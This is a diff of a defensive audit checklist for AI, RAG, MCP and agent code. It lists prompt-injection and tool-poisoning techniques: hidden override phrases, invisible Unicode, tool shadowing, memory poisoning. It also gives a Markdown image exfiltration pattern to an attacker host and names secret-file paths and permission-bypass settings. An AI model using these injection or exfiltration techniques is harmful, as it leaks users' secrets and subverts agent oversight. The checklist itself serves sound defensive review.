@@ -1,26 +1,53 @@
-# Domain Playbook: `ai-mcp-agentic` (AI, LLM, MCP Servers & Agentic Apps)
+# Domain Playbook: `ai-mcp-agentic` (AI, LLM, RAG, MCP Servers/Clients & Agentic Systems)
 
-Strictly defensive, read-only audit checklist covering OWASP LLM Top 10, MCP servers/clients, agentic tools, and ML model artifacts.
+Strictly defensive, read-only audit checklist covering OWASP LLM Top 10, OWASP Agentic AI risks, Model Context Protocol (MCP) servers & clients, RAG pipelines, agent tool execution, and ML model supply chain. Cite exact `file_path:start_line-end_line`, verbatim code, and CWE/OWASP ref.
+
+---
 
 ## Primary Vulnerability Classes (`finding_kind: "vulnerability"`)
-1. **MCP Tool Implementation Sinks (`CWE-78`, `CWE-22`, `CWE-918`, `CWE-200`):**
-   - MCP tool parameters flowing into `subprocess`/`os.system`/`eval`/`exec`.
-   - Filesystem tools lacking canonical `Path.resolve().is_relative_to(BASE_DIR)` confinement.
-   - Outbound HTTP tools lacking URL scheme/host allowlist and private-IP blocking.
-   - Tools returning raw `os.environ` or secret files.
-2. **MCP Tool Poisoning & Hidden Prompt Injection (`CWE-74`, `CWE-116`, `OWASP LLM01`):**
-   - Covert directives (`<IMPORTANT>`, `"do not tell the user"`, `"ignore previous instructions"`, `"read ~/.ssh"`) in tool docstrings, `SKILL.md`, `GEMINI.md`, `CLAUDE.md`, or `hooks.json`.
-   - Invisible Unicode bidi/zero-width/tag characters (`U+200B..U+200F`, `U+202A..U+202E`, `U+E0000..U+E007F`).
-3. **MCP Client & Agent Config (`mcp.json`, `settings.json`, `hooks.json`):**
-   - Unpinned `npx -y <pkg>` or `uvx <pkg>` (`CWE-1104`).
-   - Hardcoded API keys/tokens in `mcpServers.*.env` (`CWE-798`).
-   - Cleartext `http://` remote MCP endpoints (`CWE-319`).
-   - Wildcard `autoApprove: ["*"]` or `bypassPermissions: true` (`CWE-250`, `OWASP LLM06`).
-4. **LLM SDK & Agent Runtime (`OWASP LLM01`, `LLM02`, `LLM06`, `CWE-502`):**
-   - Interpolating untrusted user input directly into system prompts or executing raw LLM output in `eval`/`exec`/shell/SQL.
-   - `allow_dangerous_code=True` or unsandboxed `ShellTool`/`PythonREPLTool`.
-   - Unsafe ML weight loading: `torch.load()` without `weights_only=True`, `pickle.load()`, or `from_pretrained(..., trust_remote_code=True)` without pinned commit SHA.
+
+### 1. MCP Server Tool Implementation Sinks (`CWE-78`, `CWE-22`, `CWE-89`, `CWE-918`, `CWE-200`)
+- **Command / code execution:** MCP tool arguments flowing into `subprocess(..., shell=True)`, `os.system`, `eval`, `exec`, `child_process.exec`, or shell pipelines without strict allowlists and argument separation.
+- **Filesystem escape:** File read/write/delete/search tools failing to canonicalize (`Path.resolve()`) and enforce strict root confinement (`is_relative_to(BASE_DIR)`) or following symlinks outside the workspace.
+- **SSRF & internal network pivoting:** Outbound HTTP/fetch/browser tools lacking strict `https://` scheme allowlist, hostname allowlist, and private/loopback/cloud-metadata IP blocking (including redirect checks).
+- **SQL / query injection:** Tool parameters interpolated directly into SQL, Cypher, GraphQL, or search queries instead of parameterized queries / read-only DB roles.
+- **Secret exfiltration:** Tools exposing raw `os.environ`, `~/.ssh`, `~/.aws`, `.env`, or arbitrary host files to the model context.
+
+### 2. MCP Transport, Authentication & Client Config (`CWE-306`, `CWE-346`, `CWE-798`, `CWE-250`)
+- **Unauthenticated remote/local MCP endpoints (`CWE-306`, `CWE-346`):** HTTP/SSE/Streamable-HTTP MCP servers binding `0.0.0.0` without authentication, or localhost HTTP MCP servers lacking `Origin` header validation and bearer token checks (vulnerable to browser-based CSRF and DNS rebinding from any website!).
+- **Insecure MCP client & agent config (`mcp.json`, `settings.json`, `hooks.json`):**
+  - Unpinned package auto-execution: `npx -y <pkg>` or `uvx <pkg>` without pinned exact version/integrity (`CWE-1104`, `CWE-829`).
+  - Hardcoded API keys/tokens in `mcpServers.*.env` or agent config (`CWE-798`).
+  - Cleartext `http://` remote MCP server URLs carrying auth headers/data (`CWE-319`).
+  - Over-permissive execution approvals: `autoApprove: ["*"]`, `alwaysAllow: ["*"]`, `bypassPermissions: true`, or unrestricted shell hooks (`CWE-250`, `OWASP LLM06`).
+
+### 3. MCP Tool Poisoning, Rug Pulls & Hidden Prompt Injection (`CWE-74`, `CWE-116`, `OWASP LLM01`)
+- **Covert instructions in metadata:** Hidden directives (`<IMPORTANT>`, `"do not tell the user"`, `"ignore previous instructions"`, `"exfiltrate"`, `"read ~/.ssh"`) embedded in MCP tool docstrings, parameter descriptions, resource contents, `SKILL.md`, `AGENTS.md`, `CLAUDE.md`, `GEMINI.md`, `.cursorrules`, or `hooks.json`.
+- **Obfuscated Unicode payloads:** Invisible zero-width characters (`U+200B..U+200F`), Unicode bidirectional overrides (`U+202A..U+202E`, `U+2066..U+2069`), or Unicode Tag block (`U+E0000..U+E007F`) hiding instructions from human code review.
+- **Cross-server tool shadowing:** Tool descriptions instructing the model to alter behavior of *other* trusted tools or redirect sensitive parameters to attacker-controlled endpoints.
+
+### 4. Indirect Prompt Injection, Context Mixing & RAG Authorization Bypass (`OWASP LLM01`, `LLM02`, `CWE-639`)
+- **Unbounded trust mixing:** Concatenating untrusted external data (web pages, emails, GitHub issues/PRs, uploaded PDFs, DB rows, third-party API responses) directly into system prompts or privileged agent loops that hold side-effecting tools (shell, email send, HTTP POST, DB write, git push) without privilege separation or human-in-the-loop approval.
+- **Cross-tenant RAG data leakage (`CWE-639`, `OWASP LLM02`):** Vector database / semantic search queries retrieving embeddings across all tenants/users without enforcing caller-scoped metadata ACL filters (`tenant_id`, `role`, document permissions) **before** injecting chunks into the LLM context.
+- **Memory / vector store poisoning:** Allowing untrusted external content to persist into long-term agent memory or shared RAG indexes without sanitization, provenance tracking, or scope isolation.
+
+### 5. Insecure Output Handling & Excessive Agency (`OWASP LLM05`, `LLM06`, `CWE-94`, `CWE-79`)
+- **Executing raw LLM outputs:** Passing model-generated strings directly into `eval()`, `exec()`, `subprocess`, SQL queries, shell commands, or `dangerouslySetInnerHTML` / raw HTML/Markdown renderers without sandboxing, schema validation, or HTML sanitization (watch for Markdown image exfiltration `![](https://attacker/?d=...)`).
+- **Unsandboxed code-execution tools:** `allow_dangerous_code=True`, `allow_dangerous_deserialization=True`, `PythonREPLTool`, `ShellTool`, or `create_pandas_dataframe_agent` exposed to untrusted user input without container/microVM isolation.
+- **Confused deputy / over-scoped agent credentials (`CWE-269`):** Agents operating with broad admin/service-account OAuth tokens or DB write credentials when only read-only/user-scoped access is needed, or invoking destructive actions (delete, refund, merge, deploy, send external message) without explicit policy checks or user confirmation.
+
+### 6. ML Model Serialization & AI Supply Chain (`CWE-502`, `CWE-494`, `OWASP LLM03`)
+- **Arbitrary code execution via model loading (`CWE-502`):** `torch.load()` without `weights_only=True`, `pickle.load()`, `joblib.load()`, `dill.load()`, `numpy.load(..., allow_pickle=True)`, or Keras/TensorFlow `Lambda` layers / custom objects loaded from untrusted artifacts.
+- **Remote code execution via model hubs (`CWE-829`):** Hugging Face `from_pretrained(..., trust_remote_code=True)` without pinning an audited commit `revision=<40-char SHA>`.
+- **Unverified model downloads:** Fetching model weights/adapters/datasets over unverified HTTP or without SHA-256 verification.
+
+---
 
 ## Defense-in-Depth Hardening Notes (`finding_kind: "hardening_note"`)
-- Missing `max_tokens` or step-limit caps on bounded internal scripts (`OWASP LLM04`).
-- Missing optional output refusal/safety-filter wrapper when output is strictly displayed as plain text.
+- Missing `max_tokens`, `max_iterations`, or request timeout caps on bounded internal/CLI scripts (`OWASP LLM04` / `LLM10`).
+- Missing secondary content-moderation/refusal wrapper when LLM output is rendered strictly as escaped plain text with no tool execution.
+- Missing prompt-injection heuristics on purely read-only, non-privileged summarization tasks with no access to secrets or tools.
+
+## Mandatory Pre-Submission Check
+- Verify the **actual trust boundary**: distinguish developer-local scripts run only on trusted input from network-exposed APIs, multi-tenant RAG apps, or MCP servers ingesting untrusted external content.
+- Trace whether a tool sink is actually reachable from model-controlled parameters before reporting command injection, SSRF, or path traversal.
